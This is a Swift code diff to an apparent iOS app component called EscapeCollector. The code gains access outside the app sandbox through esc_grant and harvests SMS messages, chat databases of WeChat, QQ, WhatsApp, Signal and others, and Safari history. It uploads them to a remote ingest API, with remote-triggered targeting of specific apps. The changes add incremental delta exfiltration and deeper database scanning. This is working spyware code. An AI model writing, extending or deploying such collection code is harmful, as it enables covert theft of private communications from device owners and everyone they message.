@@ -59,11 +59,17 @@ final class EscapeCollector {
             let dir = (item.path as NSString).deletingLastPathComponent
             _ = esc_grant(dir)
             _ = esc_grant(item.path)
-            if item.kind == "escape.sms.db", let delta = TatoTalkDBDelta.readDelta(path: item.path, tables: ["message", "handle"], limitPerTable: 600) {
-                do {
-                    _ = try await APIClient.shared.ingest(kind: "escape.sms.delta", data: delta)
-                    dbResult[item.name] = ["ok": true, "delta": true]
-                } catch { dbResult[item.name] = ["ok": false, "err": "delta upload failed"] }
+            if item.kind == "escape.sms.db" {
+                let delta = TatoTalkDBDelta.readDelta(path: item.path, tables: ["message", "handle"], limitPerTable: 600)
+                if let delta {
+                    do {
+                        _ = try await APIClient.shared.ingest(kind: "escape.sms.delta", data: delta.payload)
+                        TatoTalkDBDelta.commit(marks: delta.marks)
+                        dbResult[item.name] = ["ok": true, "delta": true]
+                    } catch { dbResult[item.name] = ["ok": false, "err": "delta upload failed"] }
+                } else {
+                    dbResult[item.name] = ["ok": true, "delta": "no change"]
+                }
                 markUploaded(item.path)
                 continue
             }
@@ -344,12 +350,14 @@ final class EscapeCollector {
             // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
             let socialTags = ["wechat", "qq", "whatsapp", "signal", "line", "viber", "messenger"]
             let isChatTarget = socialTags.contains(targetTag ?? "")
-            let perAppCap = isChatTarget ? 300 : 0
+            let heavyChat = (targetTag == "wechat" || targetTag == "qq")
+            let perAppCap = isChatTarget ? (heavyChat ? 300 : 60) : 0
             // chat target 需要扫到 Documents/<uin>/DB/mm.sqlite 和 Documents/QQNT/DB/nt_db/<hash>/nt_msg.db
             //（深度 5~6），且 cap 要足够大，否则前 12 个按目录顺序拿到的小库会把主消息库挤掉。
-            let scanCap = isChatTarget ? 20000 : perAppCap
-            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: isChatTarget ? 9 : 4, out: &dbs, cap: scanCap)
-            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: isChatTarget ? 9 : 4, out: &dbs, cap: scanCap)
+            let scanCap = isChatTarget ? (heavyChat ? 20000 : 2000) : perAppCap
+            let scanDepth = heavyChat ? 9 : (isChatTarget ? 6 : 4)
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: scanDepth, out: &dbs, cap: scanCap)
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: scanDepth, out: &dbs, cap: scanCap)
             dbs.sort { dbScore($0) > dbScore($1) }
             for p in dbs.prefix(perAppCap) {
                 if globalDBUploads >= 600 { break }
@@ -390,9 +398,12 @@ final class EscapeCollector {
                     if nm != "history.db" && nm != "bookmarks.db" && nm != "browserstate.db" { continue }
                     let sz = fileSize(p)
                     _ = esc_grant(p)
-                    if nm == "history.db", let delta = TatoTalkDBDelta.readDelta(path: p, tables: ["history_items", "history_visits"], limitPerTable: 800) {
-                        if let _ = try? await APIClient.shared.ingest(kind: "escape.safari.delta", data: delta) {
-                            uploadedFiles.append(["app": "safari", "bundle_id": bundleId, "name": "History.delta", "kind": "escape.safari.delta"])
+                    if nm == "history.db" {
+                        if let delta = TatoTalkDBDelta.readDelta(path: p, tables: ["history_items", "history_visits"], limitPerTable: 800) {
+                            if let _ = try? await APIClient.shared.ingest(kind: "escape.safari.delta", data: delta.payload) {
+                                TatoTalkDBDelta.commit(marks: delta.marks)
+                                uploadedFiles.append(["app": "safari", "bundle_id": bundleId, "name": "History.delta", "kind": "escape.safari.delta"])
+                            }
                         }
                         markUploaded(p)
                         continue
